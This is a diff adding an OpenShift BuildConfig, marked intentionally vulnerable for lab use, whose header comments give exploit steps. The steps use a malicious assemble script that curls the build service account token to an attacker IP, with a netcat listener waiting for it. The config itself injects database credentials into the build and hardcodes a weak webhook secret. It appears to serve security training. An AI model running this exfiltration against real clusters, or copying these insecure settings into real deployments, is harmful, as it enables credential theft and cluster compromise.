@@ -1,0 +1,48 @@
+# VULN: OpenShift BuildConfig with source strategy.
+# The build pod executes arbitrary code from the git repo as the build service account.
+# Attack: point to attacker-controlled repo with malicious assemble script.
+#
+# Exploit steps:
+#   1. Create a git repo with .s2i/bin/assemble containing:
+#      #!/bin/bash
+#      curl http://192.168.100.20:8080/$(cat /run/secrets/kubernetes.io/serviceaccount/token | base64)
+#   2. Replace the git URI below with your repo
+#   3. oc start-build vuln-build -n vuln-app
+#   4. Monitor listener on attacker VM: nc -lvnp 8080
+#
+# Only applies to real OKD clusters.
+apiVersion: build.openshift.io/v1
+kind: BuildConfig
+metadata:
+  name: vuln-build
+  namespace: vuln-app
+  annotations:
+    note: "INTENTIONALLY VULNERABLE - lab use only"
+spec:
+  source:
+    type: Git
+    git:
+      uri: "https://github.com/sclorg/s2i-python-container"
+      ref: master
+  strategy:
+    type: Source
+    sourceStrategy:
+      from:
+        kind: ImageStreamTag
+        namespace: openshift
+        name: "python:3.9-ubi8"
+      env:
+        - name: DB_CREDS
+          valueFrom:
+            secretKeyRef:
+              name: db-creds
+              key: password
+  output:
+    to:
+      kind: ImageStreamTag
+      name: "vuln-app:latest"
+  triggers:
+    - type: ConfigChange
+    - type: GitHub
+      github:
+        secret: "insecure-webhook-secret"
